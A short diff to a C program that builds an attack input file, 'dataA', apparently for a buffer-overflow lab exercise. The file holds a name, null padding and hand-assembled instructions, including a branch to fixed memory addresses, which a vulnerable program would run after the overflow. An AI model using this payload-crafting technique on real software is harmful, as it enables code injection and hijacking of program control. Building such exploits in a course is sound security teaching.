@@ -20,9 +20,10 @@ int main() {
     psFile = fopen("dataA", "w");
 
     /* Name initially written with null terminating character. */
-    fprintf(psFile, "Lakshit Ahuja");
+    char name[] = "Lakshit Ahuja";
+    fprintf(psFile, name);
 
-    padding = (48 - 13) % 4;
+    padding = (48 - (sizeof(name) - 1)) % 4;
     for (i = 0; i < padding; i++)
         putc('\0', psFile);
 
@@ -35,7 +36,8 @@ int main() {
     uiData = MiniAssembler_strb(0, 1);
     fwrite(&uiData, sizeof (unsigned int), 1, psFile);
 
-    uiData = MiniAssembler_mov(30, 0x40089c);
+    uiData = MiniAssembler_b(0x40089c, 0x420058 + sizeof(name) + padding
+                                       + 3 * sizeof(unsigned int));
     fwrite(&uiData, sizeof (unsigned int), 1, psFile);
 
     for (i = 0; i < (48 - 14 - 4 * sizeof(unsigned int) - padding); i++)
